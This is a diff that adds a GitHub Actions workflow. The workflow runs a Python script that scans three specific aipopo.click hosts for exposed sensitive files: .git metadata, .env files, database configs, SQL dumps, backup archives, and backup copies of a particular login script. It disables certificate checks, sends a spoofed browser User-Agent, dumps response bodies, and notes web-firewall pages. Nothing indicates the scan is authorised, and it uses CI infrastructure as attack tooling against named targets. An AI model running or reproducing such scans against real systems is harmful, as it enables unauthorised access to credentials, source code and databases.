@@ -1,0 +1,32 @@
+name: consolefiles
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: probe console source/config backup exposure
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3
+          urllib3.disable_warnings()
+          hosts=['wss.aipopo.click','h5.aipopo.click','console-h5.aipopo.click']
+          paths=[
+           '/.git/HEAD','/.git/config','/.git/index','/.git/logs/HEAD','/api/.git/HEAD','/api/.git/config',
+           '/.env','/api/.env','/api/.env.bak','/api/config.php','/api/config.php.bak','/api/config.php~','/api/config.php.old','/api/config.php.swp',
+           '/config.php','/config.php.bak','/config/database.php','/config/database.php.bak','/api/config/database.php','/api/config/database.php.bak',
+           '/api/composer.json','/api/composer.lock','/api/vendor/composer/installed.json','/composer.json','/package.json',
+           '/api/backup.zip','/backup.zip','/linux.zip','/linux.tar.gz','/api/db.sql','/api/database.sql','/sql.sql',
+           '/api/EaodLogin.php~','/api/EaodLogin.php.bak','/api/EaodLogin.php.old','/api/EaodLogin.phps','/api/EaodLogin.php%7e',
+           '/api/README.md','/README.md','/api/.htaccess','/.htaccess','/api/phpinfo.php','/phpinfo.php'
+          ]
+          for h in hosts:
+            for p in paths:
+              try:
+                r=requests.get('https://'+h+p,timeout=10,verify=False,allow_redirects=False,headers={'User-Agent':'Mozilla/5.0'})
+                if r.status_code!=404:
+                  waf='WAF' if '网站防火墙' in r.text else ''
+                  first='站点创建成功' in r.text
+                  print('CF',h,p,r.status_code,len(r.content),r.headers.get('content-type'),waf,'DEFAULT' if first else repr(r.text[:700]),flush=True)
+              except Exception as e: print('CFERR',h,p,repr(e),flush=True)
+          PY
